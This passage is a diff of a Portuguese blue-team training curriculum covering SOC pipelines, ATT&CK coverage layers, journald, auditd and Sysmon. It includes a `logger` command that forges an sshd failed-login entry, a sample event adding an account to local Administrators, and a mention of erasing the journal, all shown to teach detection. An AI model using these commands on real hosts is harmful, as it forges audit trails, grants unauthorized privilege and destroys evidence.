@@ -11,26 +11,34 @@
   section: foundations
   title: O SOC e o caminho de um evento até o caso fechado
   status: authored
-  objective: Descrever o caminho de um evento até um caso fechado num SOC (fonte, coleta, normalização, armazenamento, regra, alerta, triagem, caso, resposta e ajuste), apontar onde cada etapa pode perder dados, medir o caminho com MTTD e MTTR e usar a Pyramid of Pain para escolher o que vale a pena detectar.
+  objective: Seguir um evento da fonte até o caso fechado num SOC, mostrar onde cada etapa pode perdê-lo, medir o caminho com MTTD e MTTR e usar a Pyramid of Pain para escolher o que vale a pena detectar.
   whyItMatters: Quem começa no blue team costuma ver só a ponta, o alerta. Se você não sabe por onde o evento passou, não consegue distinguir "não houve ataque" de "o agente estava parado" ou "o parser descartou a linha", e escolhe detectar o que é barato para o atacante trocar (um hash, um IP) em vez do que custa caro para ele (o comportamento).
   prerequisites: [secrets-threat-modeling, logs-metrics-traces]
   related: [alert-triage, incident-response-basics, attack-defend-frameworks]
   mathThreads: [probability]
   explanation: |
-    Um SOC é uma linha de produção de decisões. O evento nasce numa **fonte** (sshd, kernel, servidor web, API de nuvem), é lido por um **coletor** ou agente, viaja por um **transporte**, é **normalizado** (campos com nomes e tipos combinados), **armazenado** num índice e avaliado por **regras**, que são consultas agendadas ou em fluxo. Uma regra que casa gera um **alerta**, que entra numa fila de **triagem**. O nível 1 (L1) classifica e decide; o que é real vira **caso** e sobe para quem investiga (L2/L3), que conduz a **resposta**. O que se aprendeu volta como **ajuste** da regra, da coleta ou do hardening.
+    Todo alerta é o fim de uma linha de montagem: o evento nasce numa fonte, é coletado, transportado, normalizado, armazenado e avaliado por uma regra; o que casa vira alerta, a triagem decide se ele vira caso, e o caso termina em resposta e em ajuste da regra ou da coleta. Cada seta pode perder o evento sem barulho nenhum, por isso a primeira pergunta de um SOC não é "temos regra?", e sim "temos **visibilidade**?". A linha inteira cabe na sua máquina:
 
-    Cada seta desse desenho é um ponto de perda:
-    - o agente parou ou perdeu a conexão e acumulou fila;
-    - o parser não reconheceu o formato e descartou a linha (ou a jogou num campo "mensagem" que nenhuma regra lê);
-    - o relógio da fonte está errado e o evento cai fora da janela da regra;
-    - a retenção expirou antes da investigação;
-    - a regra foi desligada por ruído e ninguém registrou.
+    ```bash
+    $ logger -p auth.warning -t lab-soc "evento de teste"     # fonte
+    $ journalctl -t lab-soc -n 1 -o json |                      # armazenamento e campos
+        jq '{SYSLOG_IDENTIFIER, _COMM, _TRANSPORT, PRIORITY, MESSAGE}'
+    {
+      "SYSLOG_IDENTIFIER": "lab-soc",
+      "_COMM": "logger",
+      "_TRANSPORT": "syslog",
+      "PRIORITY": "4",
+      "MESSAGE": "evento de teste"
+    }
+    $ journalctl -t lab-soc --since "1 min ago" -q | grep -q 'evento de teste' && echo ALERTA   # regra
+    ALERTA
+    ```
 
-    Por isso a primeira pergunta de um SOC não é "temos regra para isso?", e sim "**temos visibilidade** disso?". Ausência de alerta só significa ausência de ataque quando a fonte, a coleta e a regra foram testadas.
+    O `_TRANSPORT=syslog` mostra o caminho: o `logger` escreveu no socket `/dev/log`, o journald gravou e a "regra" leu de lá. Se a consulta procurasse outro identificador, se o journald descartasse a mensagem por rate limit ou se a janela `--since` fosse curta demais para um evento atrasado, o `ALERTA` simplesmente não apareceria, sem erro nenhum. Num SOC de verdade os buracos são os mesmos: agente parado, parser que não entende a linha, relógio errado na fonte, retenção vencida, regra desligada por ruído. Ausência de alerta só prova ausência de ataque quando fonte, coleta e regra foram testadas.
 
-    Duas métricas medem a linha: **MTTD** (tempo médio entre o primeiro evento malicioso e a detecção) e **MTTR** (tempo médio até responder ou recuperar; cada equipe define o ponto final e precisa escrever qual é). Por regra, mede-se o volume de alertas e a fração de verdadeiros positivos, que diz se a regra paga o tempo de quem tria.
+    Duas métricas medem a linha: **MTTD**, do primeiro evento malicioso até a detecção, e **MTTR**, até responder ou recuperar, com o ponto final escrito pela equipe. Por regra, acompanhe o volume de alertas e a fração de verdadeiros positivos.
 
-    A **Pyramid of Pain**, de David Bianco, ordena os indicadores pelo custo que você impõe ao adversário quando os detecta: na base, **hashes** (mudar um byte do arquivo troca o hash), depois **IPs** e **domínios** (trocar é barato), **artefatos de rede e de host** (um caminho de arquivo, um User-Agent, uma chave de registro), **ferramentas** e, no topo, **TTPs**, o comportamento. Detectar no topo é mais difícil e gera mais falsos positivos, mas obriga o atacante a mudar o jeito de trabalhar. Ao longo do ramo, cada detecção que você escrever terá um nível da pirâmide anotado.
+    A **Pyramid of Pain**, de David Bianco, ordena o que detectar pelo custo imposto ao adversário: hashes na base (um byte muda o hash), depois IPs e domínios, artefatos de rede e de host, ferramentas e, no topo, TTPs, o comportamento. Detectar no topo é mais difícil e gera mais falso positivo, mas obriga o atacante a mudar o jeito de trabalhar.
   misconceptions:
     - claim: Se nenhum alerta disparou, não houve ataque.
       correction: Só vale se a fonte gerou o evento, o coletor o entregou, o parser o entendeu e a regra foi testada contra ele. Sem esses testes, silêncio pode ser só um ponto cego.
@@ -104,22 +112,30 @@
   title: ATT&CK, D3FEND e Kill Chain como mapas de cobertura
   status: authored
   objective: Ler uma técnica do MITRE ATT&CK a partir das seções de detecção e mitigação, ligá-la às fontes de log do seu lab e às contramedidas do D3FEND, e pintar uma camada no ATT&CK Navigator que separe "temos log", "temos regra" e "regra testada".
-  whyItMatters: Sem um mapa, a defesa vira uma lista de regras soltas que ninguém sabe o que cobrem. O ATT&CK dá nomes estáveis ao comportamento do adversário e o D3FEND dá nomes às contramedidas; usados juntos, mostram onde você é cego. Usados como checklist, viram teatro de cobertura.
+  whyItMatters: Sem um mapa, a defesa vira uma lista de regras soltas que ninguém sabe o que cobrem. ATT&CK e D3FEND dão nomes comuns ao comportamento do adversário e às contramedidas e mostram onde você é cego, desde que a cobertura seja provada, e não só pintada.
   prerequisites: [soc-detection-response-model]
   related: [detection-engineering-hunting, threat-intel-sharing, sigma-detection-rules]
   explanation: |
-    O **ATT&CK** organiza o comportamento observado de adversários em três níveis:
-    - **táticas**, o objetivo de curto prazo (Initial Access, Persistence, Privilege Escalation, Command and Control...);
-    - **técnicas** e **subtécnicas**, o como (T1136.001, Create Account: Local Account; T1071, Application Layer Protocol);
-    - **procedimentos**, a forma concreta como um grupo usou a técnica.
+    O **ATT&CK** dá nomes estáveis ao comportamento do adversário em três níveis: a tática é o objetivo (Persistence, Command and Control), a técnica ou subtécnica é o como (T1136.001, Create Account: Local Account) e o procedimento é o jeito concreto como um grupo a usou. O defensor lê cada página de técnica pelas seções Detection, que hoje apontam para estratégias de detecção com analytics por plataforma, e Mitigations. O uso honesto do mapa é como **matriz de cobertura**, registrada numa camada do ATT&CK Navigator:
 
-    Cada técnica traz **Mitigations** e uma parte de **Detection**, que hoje aponta para **estratégias de detecção** (como a DET0463 usada em alert-triage), cada uma com analytics por plataforma. Para o ramo Blue Team, leia as páginas de técnica a partir dessas seções.
+    ```json
+    {
+      "name": "Cobertura do lab",
+      "domain": "enterprise-attack",
+      "techniques": [
+        { "techniqueID": "T1136.001", "tactic": "persistence", "score": 3,
+          "comment": "regra testada: linha 'new user' do useradd no journal" },
+        { "techniqueID": "T1071", "tactic": "command-and-control", "score": 1,
+          "comment": "só telemetria: conn.log do Zeek, nenhuma regra ainda" }
+      ]
+    }
+    ```
 
-    O **D3FEND** é o espelho defensivo: um grafo de contramedidas organizado nas táticas **Model, Harden, Detect, Isolate, Deceive, Evict e Restore**, ligado às técnicas ofensivas pelos artefatos digitais que ambas tocam (um processo, uma conexão, uma conta). A técnica D3-NTA (Network Traffic Analysis), por exemplo, é o que o Zeek do seu lab faz.
+    Na convenção deste lab, o score tem três estados: 1, existe telemetria que mostraria a técnica; 2, existe regra; 3, a regra foi testada com um evento real ou sintético. O comentário diz que evidência sustenta a nota, e o JSON vai para o Git junto das regras. Pintar a matriz de verde não prova nada: uma técnica tem muitos procedimentos, e uma regra pega só alguns.
 
-    A **Cyber Kill Chain** da Lockheed Martin descreve a intrusão em sete etapas lineares (reconhecimento, armamento, entrega, exploração, instalação, comando e controle, ações no objetivo). É útil para perguntar "quanto antes eu quebro a cadeia?", mas muitos incidentes não são lineares (um insider, uma credencial de nuvem vazada), e é aí que o ATT&CK, sem ordem obrigatória, descreve melhor.
+    O **D3FEND** é o espelho defensivo: um grafo de contramedidas nas táticas Model, Harden, Detect, Isolate, Deceive, Evict e Restore, ligado às técnicas ofensivas pelos artefatos que ambas tocam (processo, conexão, conta). A D3-NTA (Network Traffic Analysis), por exemplo, é o que o Zeek do lab faz.
 
-    O uso honesto desses mapas é como **matriz de cobertura** com três estados por técnica: há **telemetria** que mostraria a técnica; há **regra**; a regra foi **testada** com um evento real ou sintético. Pintar a matriz inteira de verde não significa nada: uma técnica tem muitos procedimentos, e uma regra pega só alguns. O ATT&CK Navigator salva essas camadas em JSON, que você pode versionar junto com as regras.
+    A **Cyber Kill Chain** da Lockheed Martin descreve a intrusão em sete etapas lineares, do reconhecimento às ações no objetivo. Serve para perguntar "quanto antes eu quebro a cadeia?", mas muitos incidentes não são lineares (um insider, uma credencial de nuvem vazada), e aí o ATT&CK, sem ordem obrigatória, descreve melhor.
   misconceptions:
     - claim: O objetivo é cobrir 100% da matriz do ATT&CK.
       correction: Cobertura é por procedimento e por fonte de dado, não por célula. Priorize as técnicas relevantes para o seu ambiente e prove cada cobertura com um teste.
@@ -192,23 +208,30 @@
   section: foundations
   title: Montar o laboratório defensivo e gerar a própria telemetria
   status: authored
-  objective: Montar um laboratório isolado (uma ou duas VMs, ou containers) com coleta centralizada de logs, relógios sincronizados e snapshots, gerar eventos conhecidos de propósito e manter um inventário de telemetria que diga o que cada fonte registra, onde e por quanto tempo.
-  whyItMatters: Todo o resto do ramo depende de ter eventos para olhar. Usar logs de terceiros ou malware real para começar é arriscado e ensina pouco, porque você não sabe o que aconteceu. Com telemetria gerada por você, cada linha tem gabarito, e dá para errar, restaurar o snapshot e tentar de novo.
+  objective: Montar um laboratório isolado com coleta centralizada, relógios sincronizados e snapshots, gerar eventos conhecidos de propósito e manter um inventário do que cada fonte registra, onde e por quanto tempo.
+  whyItMatters: Todo o resto do ramo depende de ter eventos para olhar, e eventos gerados por você têm gabarito. Começar com logs de terceiros ou malware real é arriscado e ensina pouco, porque você não sabe o que aconteceu.
   prerequisites: [soc-detection-response-model, processes-syscalls]
   related: [containers-deployment, auth-log-sources, siem-search-correlation]
   explanation: |
-    Um laboratório defensivo tem quatro peças: **sensores** (o que gera evento: journald, auditd, Sysmon, o servidor web, um sensor de rede), **coletor** (agente que lê e envia), **armazenamento com busca** (um SIEM ou, no mínimo, arquivos JSON e `jq`) e **interface** para consultar e criar alertas.
+    Um laboratório defensivo tem quatro peças: **sensores** que geram eventos (journald, auditd, Sysmon, o servidor web, um sensor de rede), um coletor que os envia, um armazenamento com busca e uma interface para consultar e alertar. O mecanismo cabe numa VM só: journald e auditd como sensores, `journalctl -o json` como coletor e um arquivo JSON Lines consultado com `jq` ou SQLite. Um SIEM como o Wazuh (a documentação pede 4 vCPU, 8 GiB de RAM e 50 GB para até 25 agentes) acrescenta escala e interface, não o conceito.
 
-    Há dois tamanhos razoáveis:
-    - **Lab mínimo**, numa VM só: journald + auditd + um nginx em container, com os eventos exportados em JSON (`journalctl -o json`) e consultados com `jq` ou SQLite. Cabe em qualquer notebook.
-    - **Lab com SIEM**: o **Wazuh** instala indexer, server e dashboard num host com o assistente (`wazuh-install.sh -a`); a documentação pede 4 vCPU, 8 GiB de RAM e 50 GB para 1 a 25 agentes. Uma segunda VM com o agente vira o "endpoint monitorado". O **Security Onion** junta monitoramento de rede e logs, mas pede bem mais hardware.
+    O produto do lab é o **inventário de telemetria**: para cada fonte, um evento que você sabe gerar, a consulta que o encontra, o atraso e a retenção. Uma linha dele:
 
-    Três cuidados fazem o lab servir para investigação:
-    - **Isolamento.** Rede host-only ou rede interna do hipervisor; nada de expor o lab à internet. Containers isolam processos, não são sandbox para malware.
-    - **Tempo.** Linha do tempo exige relógios certos: confira `timedatectl` em cada VM e mantenha NTP ligado. Uma VM restaurada de snapshot volta com o relógio do snapshot até sincronizar.
-    - **Snapshots.** Tire um antes de cada experimento; restaurar é o seu "desfazer".
+    ```yaml
+    - fonte: journald (sudo, via PAM)
+      evento_de_teste: "sudo -k; sudo true   # errando a senha uma vez"
+      consulta: "journalctl _COMM=sudo --since '5 min ago' -o json"
+      aparece_em: "journal local; auth.log só se houver rsyslog"
+      atraso: "medido: horário na mensagem x __REALTIME_TIMESTAMP"
+      retencao: "SystemMaxUse= do journald.conf (padrão: 10% do disco, no máximo 4G)"
+      quem_apaga: "root (journalctl --vacuum-time=, ou apagando /var/log/journal)"
+    ```
 
-    A telemetria vem de ações suas, sempre na própria VM: errar a senha do sudo, criar e remover uma conta, fazer requisições ao seu nginx, rodar `logger`. Exemplos com IP usam os blocos de documentação da RFC 5737 e nomes de domínio terminados em `.example`, reservados para documentação. Por fim, o **inventário de telemetria**: uma tabela com fonte, evento de teste, onde aparece, atraso e retenção. É ela que diz o que o lab consegue ver.
+    Sem essa tabela, "não vimos nada" não quer dizer nada, porque você não sabe se a fonte existia nem por quanto tempo guardava. A coluna de retenção é a que mais surpreende: conforme o `Storage=` do journald.conf (o padrão é decidido na compilação e varia entre distribuições), o journal pode ficar só em memória e sumir no reboot.
+
+    Três cuidados fazem o lab servir para investigação. Isolamento: rede host-only ou interna do hipervisor, nada exposto à internet; container isola processo, mas compartilha o kernel e não é sandbox para código não confiável. Tempo: linha do tempo exige relógios certos, então confira `timedatectl` em cada VM e mantenha o NTP ligado; uma VM restaurada de snapshot volta com o relógio do snapshot até sincronizar. Snapshots: um antes de cada experimento é o seu desfazer.
+
+    A telemetria vem de ações suas, sempre na própria VM: errar a senha do sudo, criar e remover uma conta, fazer requisições ao seu nginx, rodar `logger`. Os exemplos usam IPs da RFC 5737 e domínios `.example`, reservados para documentação.
   misconceptions:
     - claim: Sem um SIEM comercial não dá para estudar detecção.
       correction: O mecanismo (evento, campo, consulta, janela, alerta) aparece inteiro com journald, auditd, JSON e jq. O SIEM acrescenta escala e interface, não o conceito.
@@ -286,26 +309,31 @@
   prerequisites: [authentication-sessions, processes-syscalls, defensive-home-lab]
   related: [logs-metrics-traces, tcp-udp-sockets, filesystem-permissions]
   explanation: |
-    Um login por SSH passa por várias camadas, e cada uma pode registrar algo. O `sshd` decide o método (senha, chave), o **PAM** (`pam_unix`) confere a senha e abre a sessão, e ambos chamam `syslog(3)`, que escreve no socket `/dev/log`. Num sistema com systemd quem escuta esse socket é o **journald**, que guarda cada evento como um registro com campos, em arquivos binários lidos pelo `journalctl`.
+    Um login por SSH passa por camadas que registram coisas diferentes: o `sshd` decide o método, o **PAM** (`pam_unix`) confere a senha e abre a sessão, e ambos chamam `syslog(3)`, que escreve no socket `/dev/log`. Num sistema com systemd, quem escuta ali é o **journald**, que guarda cada evento como um registro com campos. A mensagem é texto que o cliente escolhe; os campos com `_` na frente o journald preenche sozinho. Veja uma linha forjada por um usuário comum (saída observada):
 
-    Os campos do journal se dividem em dois grupos:
-    - os que o **cliente envia**, como `MESSAGE`, `SYSLOG_IDENTIFIER`, `PRIORITY` e `SYSLOG_FACILITY` (4 = auth, 10 = authpriv);
-    - os **confiáveis**, com `_` na frente (`_PID`, `_UID`, `_COMM`, `_SYSTEMD_UNIT`, `_HOSTNAME`), que o próprio journald preenche a partir do processo que escreveu e que o cliente não consegue falsificar.
+    ```bash
+    $ logger -p auth.notice -t lab-sshd "Failed password for root from 203.0.113.45 port 41030 ssh2"
+    $ journalctl -t lab-sshd -n 1 -o json | jq '{SYSLOG_IDENTIFIER, SYSLOG_FACILITY, PRIORITY, _UID, _COMM, MESSAGE}'
+    {
+      "SYSLOG_IDENTIFIER": "lab-sshd",
+      "SYSLOG_FACILITY": "4",
+      "PRIORITY": "5",
+      "_UID": "1000",
+      "_COMM": null,
+      "MESSAGE": "Failed password for root from 203.0.113.45 port 41030 ssh2"
+    }
+    ```
 
-    O arquivo de texto `/var/log/auth.log` (Debian e Ubuntu) ou `/var/log/secure` (família Red Hat) só existe se um daemon de syslog como o **rsyslog** estiver instalado e tiver uma regra mandando as facilities `auth`/`authpriv` para ele. Ali o evento vira uma linha `data host programa[pid]: mensagem`, e os campos confiáveis somem. Por isso `logger -t sshd "Failed password..."`, que qualquer usuário local pode rodar, produz uma linha quase igual à do sshd de verdade; no journal, `_COMM=logger` denuncia a origem.
+    Com `-t sshd`, só o identificador mudaria, e no `/var/log/auth.log` (ou `/var/log/secure`) a linha ficaria quase igual à de um sshd real: esse arquivo só existe se um rsyslog gravar as facilities auth e authpriv (4 e 10), e nele os campos confiáveis somem. No journal o forjado se entrega: o sshd real escreve com `_UID=0`, dentro da unidade `ssh.service` (Debian e Ubuntu) ou `sshd.service`. `_UID` e `_PID` vêm das credenciais do socket, garantidas pelo kernel; `_COMM` o journald lê do `/proc`, e repetindo o teste ele ora vem `logger`, ora vazio, porque o logger às vezes termina antes da leitura.
 
-    A mensagem do sshd é **texto livre**, não um formato estável: `Failed password for root from 203.0.113.45 port 41030 ssh2`, `Failed password for invalid user admin from ...`, `Invalid user admin from ...`, `Accepted publickey for deploy from ...`. Um parser precisa tratar cada variante e não pode quebrar com linhas inesperadas.
+    O texto do sshd também não é formato estável: `Failed password for invalid user admin from ...`, `Invalid user admin from ...`, `Accepted publickey for deploy from ...`. O parser precisa tratar cada variante sem quebrar.
 
-    No **Windows** o evento já nasce estruturado, no log Security:
-    - **4624** (logon bem-sucedido) e **4625** (falha) trazem `Logon Type` (2 interativo, 3 rede, 10 RemoteInteractive, isto é, RDP), a conta, `Workstation Name` e `Source Network Address`;
-    - no 4625, `Status` e `Sub Status` dizem o motivo: `0xC000006A` é senha errada e `0xC0000064` é usuário inexistente; muitos `0xC0000064` seguidos sugerem enumeração de usuários.
-
-    A pergunta que vale nos dois sistemas é a mesma do OWASP: o evento diz **quando** (com fuso), **onde** (host, serviço), **quem** (conta e IP de origem) e **o quê** (sucesso, falha e motivo)?
+    No **Windows** o evento nasce estruturado, no log Security: o 4624 (sucesso) e o 4625 (falha) trazem `Logon Type` (2 interativo, 3 rede, 10 RDP), a conta e `Source Network Address`; no 4625, `Status` e `Sub Status` dão o motivo (`0xC000006A` senha errada, `0xC0000064` usuário inexistente, cuja repetição sugere enumeração). Nos dois sistemas a pergunta é a mesma: o evento diz quando, com fuso, onde, quem e o quê?
   misconceptions:
     - claim: Se /var/log/auth.log não existe, a máquina não registra logins.
       correction: Em sistemas com systemd o registro fica no journal; o arquivo de texto só existe quando há um rsyslog configurado. Consulte com journalctl antes de concluir qualquer coisa.
     - claim: 'Uma linha "sshd[...]: Failed password" no auth.log prova que o sshd tentou autenticar alguém.'
-      correction: Qualquer processo local pode escrever no syslog com a tag sshd. No journal, os campos com underscore (_COMM, _PID, _SYSTEMD_UNIT) mostram quem realmente escreveu.
+      correction: Qualquer processo local pode escrever no syslog com a tag sshd. No journal, _UID e _PID, que vêm do kernel, mostram quem realmente escreveu (o sshd real escreve como root, dentro da unidade do SSH); _COMM e _SYSTEMD_UNIT ajudam, mas podem faltar quando o processo já terminou.
     - claim: O evento 4625 sempre significa senha errada.
       correction: É qualquer falha de logon; o motivo está em Status e Sub Status (usuário inexistente, conta desabilitada, fora do horário permitido, conta bloqueada, entre outros).
   resources:
@@ -323,7 +351,7 @@
       - "Compare os dois eventos com `journalctl -o verbose -n 20` e, se existir, com `sudo tail -n 20 /var/log/auth.log`."
       - "Abra a página do evento 4625 da Microsoft e preencha uma tabela ligando cada campo Linux que você anotou ao campo equivalente do 4625 (conta, IP de origem, motivo da falha, tipo de logon, processo)."
     checks:
-      - A tabela mostra os campos do evento real e do forjado lado a lado, com _COMM=logger no forjado.
+      - A tabela mostra os campos do evento real e do forjado lado a lado, com o _UID da sua usuária (não 0) no forjado e _COMM=logger quando o journald conseguiu lê-lo.
       - O mapeamento Linux para 4625 aponta onde cada informação falta (por exemplo, o sudo local não tem IP de origem).
   experiment:
     title: Onde o evento mora em cada camada
@@ -347,7 +375,7 @@
   evidencePrompts:
     - Saída de journalctl -o verbose dos dois eventos, com os campos com underscore destacados.
     - Tabela de correspondência entre os campos Linux e os campos do 4625.
-  firstAction: "Rode `journalctl -p warning --since today | head` e depois `journalctl _COMM=sshd -n 5 -o verbose` (ou `_COMM=sudo` se não houver SSH) e anote quais campos começam com underscore."
+  firstAction: Rode `journalctl -p warning --since today | head` e depois `journalctl _COMM=sudo -n 5 -o verbose`, e anote quais campos começam com underscore.
   kit:
     - term: "journalctl -u ssh --since \"1 hour ago\""
       use: "Ver só os eventos da unidade do SSH num período (a unidade é ssh no Debian e Ubuntu, sshd na família Red Hat)."
@@ -381,21 +409,27 @@
   title: Telemetria Linux com auditd
   status: authored
   objective: Escrever regras do auditd para execução de processos e alteração de arquivos sensíveis, ler os registros que um único evento gera (SYSCALL, EXECVE, PATH, PROCTITLE), atribuir a ação a quem fez login usando o auid e medir o custo em volume de cada regra.
-  whyItMatters: O journal conta o que os programas decidiram registrar; o auditd registra o que o kernel viu acontecer, inclusive em programas que não logam nada. É a fonte que mostra "quem rodou chage -l" ou "quem mexeu em /etc/passwd", e é a que as regras Sigma de Linux mais usam. Uma regra mal escrita, porém, enche o disco ou deixa um buraco silencioso.
+  whyItMatters: O journal conta o que os programas decidiram registrar; o auditd registra o que o kernel viu acontecer e responde "quem mexeu em /etc/passwd" mesmo depois de um sudo. Uma regra mal escrita, porém, enche o disco ou deixa um buraco silencioso.
   prerequisites: [auth-log-sources, processes-syscalls]
   related: [file-descriptors, filesystems, sigma-detection-rules, host-triage-timeline]
   explanation: |
-    O **subsistema de auditoria** mora no kernel. Regras carregadas com `auditctl` dizem quais syscalls ou caminhos observar; quando uma regra casa, o kernel monta registros e o daemon **auditd** os grava em `/var/log/audit/audit.log`.
+    O **subsistema de auditoria** mora no kernel: regras carregadas com `auditctl` dizem quais syscalls ou caminhos observar, e quando uma casa, o kernel monta registros que o daemon auditd grava em `/var/log/audit/audit.log`. Isso pega até programas que não logam nada. Com a regra `-a always,exit -F arch=b64 -S execve -k exec`, um único `sudo passwd -S aluna` vira algo assim (formato do audit.log, valores sintéticos, campos e registros encurtados):
 
-    Há dois tipos de regra:
-    - **syscall**: `-a always,exit -F arch=b64 -S execve -k exec` avalia na saída de cada `execve` de 64 bits e marca o evento com a chave `exec`. A manpage recomenda pôr `-F arch=` antes de `-S`, porque o número da syscall depende da arquitetura; num sistema x86_64 que roda binários de 32 bits, uma regra só com `b64` deixa as chamadas de 32 bits passarem.
-    - **watch de arquivo**: `-w /etc/passwd -p wa -k identity` observa escrita e mudança de atributo. A manpage marca essa forma como lenta e mostra a equivalente com `-F path=/etc/passwd -F perm=wa`.
+    ```
+    type=SYSCALL msg=audit(1796884200.123:4567): arch=c000003e syscall=59 success=yes exit=0 ppid=2201 pid=2245 auid=1000 uid=0 euid=0 tty=pts0 ses=3 comm="passwd" exe="/usr/bin/passwd" key="exec"
+    type=EXECVE msg=audit(1796884200.123:4567): argc=3 a0="passwd" a1="-S" a2="aluna"
+    type=CWD msg=audit(1796884200.123:4567): cwd="/home/aluna"
+    type=PATH msg=audit(1796884200.123:4567): item=0 name="/usr/bin/passwd" nametype=NORMAL
+    type=PROCTITLE msg=audit(1796884200.123:4567): proctitle=706173737764002D5300616C756E61
+    ```
 
-    Uma única execução gera **vários registros** com o mesmo identificador `msg=audit(1765600000.123:4567)` (horário em segundos desde a época e número de série): `SYSCALL` (quem, qual syscall, sucesso, `exe`, `pid`, `ppid`, `uid`, `auid`), `EXECVE` (`argc`, `a0`, `a1`...), `CWD`, `PATH` (cada arquivo tocado) e `PROCTITLE` (a linha de comando em hexadecimal). Juntar os registros pelo número de série é o trabalho do `ausearch -i`, que também traduz números em nomes.
+    Todos os registros têm o mesmo `msg=audit(segundos.milissegundos:série)`: são um evento só, e juntá-los pelo número de série é o trabalho do `ausearch -i`, que também traduz números em nomes. O `PROCTITLE` vem em hexadecimal porque os argumentos são separados por bytes nulos (`passwd`, `-S`, `aluna`).
 
-    O campo mais valioso é o **auid** (audit UID, ou login UID): o usuário que fez login, que **não muda** com `sudo` ou `su`. Se `alice` roda `sudo -i` e depois apaga um arquivo, o `uid` é 0, mas o `auid` continua sendo o de alice. É por isso que o auditd responde "quem foi" melhor que o journal.
+    O campo que vale a ferramenta é o **auid** (login UID): o usuário que fez login, que não muda com `sudo` ou `su`. Aqui `uid=0` diz que o comando rodou como root, mas `auid=1000` diz quem estava no teclado. É por isso que o auditd responde "quem foi" melhor que o journal.
 
-    Toda regra tem custo: `execve` num servidor ocupado gera milhares de eventos por minuto. Use chaves (`-k`) para filtrar, `aureport` para ver volume e exclusões explícitas e documentadas quando algo for ruído conhecido. As regras persistentes ficam em `/etc/audit/rules.d/`; a opção `-e 2` torna a configuração imutável até o próximo boot, o que impede um atacante de desligar a auditoria sem reiniciar.
+    A armadilha é a arquitetura. O número da syscall depende dela (59 é o `execve` no x86_64), e a manpage pede `-F arch=` antes de `-S`; uma regra só com `b64` deixa passar as chamadas de 32 bits, então escreva as duas. Para arquivos, prefira `-F path=/etc/passwd -F perm=wa` à forma `-w`, que a manpage marca como lenta.
+
+    Toda regra custa: `execve` num servidor ocupado gera milhares de eventos por minuto. Use chaves (`-k`) para filtrar, meça o volume com `aureport` e documente cada exclusão. As regras persistentes ficam em `/etc/audit/rules.d/`, e `-e 2` torna a configuração imutável até o próximo boot.
   misconceptions:
     - claim: Depois de sudo, o log mostra root e não dá para saber quem foi.
       correction: O auditd grava o auid, o usuário do login original, que sobrevive a sudo e su. Procure com `ausearch -ua <usuário> -i`.
@@ -418,7 +452,7 @@
       - "Leia com `sudo ausearch -k exec -i --start recent` e ache os registros SYSCALL, EXECVE e PROCTITLE de cada comando; anote `a0`, `a1`, `uid`, `auid` e `exe`."
       - "Crie e remova uma conta descartável (`sudo useradd -M lab-aud` e `sudo userdel lab-aud`) e encontre os eventos com `sudo ausearch -k identity -i`."
     checks:
-      - O registro EXECVE do segundo comando mostra a0=passwd e a1=-S, com uid de root e auid do seu usuário.
+      - No segundo comando, o registro EXECVE mostra a0=passwd e a1=-S, e o SYSCALL do mesmo evento mostra uid de root e auid do seu usuário.
       - Você explica por que um único comando gerou vários registros com o mesmo número de série.
   experiment:
     title: Quanto custa uma regra de execve
@@ -472,26 +506,32 @@
   section: logs-telemetry
   title: Windows Event Log e Sysmon
   status: authored
-  objective: Ler os Event IDs essenciais do log Security do Windows (logon, criação de processo, contas e grupos, limpeza de log), instalar o Sysmon com uma configuração explícita e usar os eventos 1, 3, 11 e 22 com o ProcessGuid para reconstruir o que um processo fez.
+  objective: Ler os Event IDs essenciais do log Security do Windows, instalar o Sysmon com uma configuração explícita e usar os eventos 1, 3, 11 e 22, ligados pelo ProcessGuid, para reconstruir o que um processo fez.
   whyItMatters: A maior parte dos endpoints corporativos é Windows, e o log Security sozinho, com a política padrão, mostra pouco. Saber quais eventos importam, o que precisa ser ligado na política e o que o Sysmon acrescenta é o que separa "não temos log disso" de "temos, mas não ligamos".
   prerequisites: [auth-log-sources]
   related: [linux-audit-telemetry, sigma-detection-rules, host-triage-timeline]
   explanation: |
-    O Windows grava eventos em **canais**: Security, System, Application e canais de aplicação como `Microsoft-Windows-Sysmon/Operational`. O que entra no Security depende da **política de auditoria** (Advanced Audit Policy): muitos itens vêm como "Not Configured", e a própria Microsoft avisa que alguns eventos só aparecem depois de configurar a política.
+    O Windows grava eventos em canais: Security, System, Application e canais de aplicação como `Microsoft-Windows-Sysmon/Operational`. O que entra no Security depende da **política de auditoria** (Advanced Audit Policy): muitos itens vêm como "Not Configured", e o 4688 (processo criado) só traz a linha de comando com uma configuração adicional. O **Sysmon**, um serviço com driver, preenche essa lacuna. Um `net localgroup` rodado num prompt de administrador aparece assim no evento 1 (campos do formato documentado, valores sintéticos):
 
-    O Appendix L da Microsoft classifica os eventos por criticidade potencial. **High** significa que uma única ocorrência merece investigação (por exemplo, **4719**, política de auditoria alterada); **Medium** e **Low** só quando fogem da linha de base. Os que você mais vai ler:
-    - **4624 / 4625 / 4634**: logon, falha, logoff (vistos em auth-log-sources); **4648**, logon com credenciais explícitas; **4672**, privilégios especiais no logon;
-    - **4688**: processo criado (a linha de comando depende de configuração adicional da política);
-    - **4697**: tentativa de instalar serviço; **4698**: tarefa agendada criada;
-    - **4720 / 4726**: conta criada ou removida; **4728 / 4732**: membro adicionado a grupo global ou local de segurança; **4740**: conta bloqueada;
-    - **1102**: o log de auditoria foi limpo (Medium to High).
+    ```
+    Event ID 1 (Process Create), canal Microsoft-Windows-Sysmon/Operational
+    UtcTime: 2026-12-10 06:31:07.412
+    ProcessGuid: {cea6ce5a-e0a3-6757-3c01-000000001200}
+    ProcessId: 5120
+    Image: C:\Windows\System32\net.exe
+    CommandLine: net localgroup Administrators labteste /add
+    User: LAB-WIN01\aluna
+    IntegrityLevel: High
+    ParentProcessGuid: {cea6ce5a-e09f-6757-2e01-000000001200}
+    ParentProcessId: 4388
+    ParentImage: C:\Windows\System32\cmd.exe
+    ```
 
-    O **Sysmon** é um serviço com driver que grava no canal Sysmon/Operational, com horários em UTC:
-    - **1 (Process creation)**: linha de comando completa do processo e do pai, hashes e o **ProcessGuid**, único por processo, que permite correlacionar mesmo quando o Windows reutiliza o PID;
-    - **3 (Network connection)**: conexão TCP/UDP ligada ao processo, desligada por padrão;
-    - **11 (FileCreate)** e **22 (DNSEvent)**: arquivo criado e consulta DNS feita por um processo.
